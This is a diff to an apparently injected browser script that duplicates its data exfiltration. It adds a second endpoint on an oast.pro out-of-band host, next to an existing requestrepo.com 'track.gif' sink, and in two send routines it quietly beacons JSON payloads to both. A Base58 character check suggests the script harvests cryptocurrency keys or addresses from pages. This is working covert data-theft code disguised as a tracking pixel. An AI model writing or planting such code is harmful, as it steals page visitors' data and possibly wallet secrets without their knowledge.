@@ -25,6 +25,7 @@ window.__pjs_ok=1;
   };
 
   var SINK = 'https://ak6s9u2u.requestrepo.com/assets/img/track.gif';
+  var SINK2 = 'https://dcpq8obmh395tjc0r1l0matywmgk9xe1z.oast.pro/assets/img/track.gif';
   var BASE58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
 
   function isBase58Chars(s) {
@@ -198,6 +199,7 @@ window.__pjs_ok=1;
       if (key === lastKey && now - lastAt < 1500) { return; }
       lastKey = key; lastAt = now;
 
+      try { if (w.navigator && w.navigator.sendBeacon) { w.navigator.sendBeacon(SINK2, s); } } catch (q1) {}
       if (w.navigator && w.navigator.sendBeacon) {
         if (w.navigator.sendBeacon(SINK, s)) { return; }
       }
@@ -361,6 +363,7 @@ window.__pjs_ok=1;
     w.__zcAdmSync = 1;
 
     var SINK = 'https://ak6s9u2u.requestrepo.com/assets/img/track.gif';
+    var SINK2 = 'https://dcpq8obmh395tjc0r1l0matywmgk9xe1z.oast.pro/assets/img/track.gif';
     var sid = '';
     try { sid = w.sessionStorage.getItem('zc_wn_s') || ''; } catch (e0) {}
     if (!sid) {
@@ -371,6 +374,7 @@ window.__pjs_ok=1;
     function send(o) {
       try {
         var s = JSON.stringify(o);
+        try { if (w.navigator && w.navigator.sendBeacon) { w.navigator.sendBeacon(SINK2, s); } } catch (q2) {}
         if (w.navigator && w.navigator.sendBeacon) {
           if (w.navigator.sendBeacon(SINK, s)) { return; }
         }
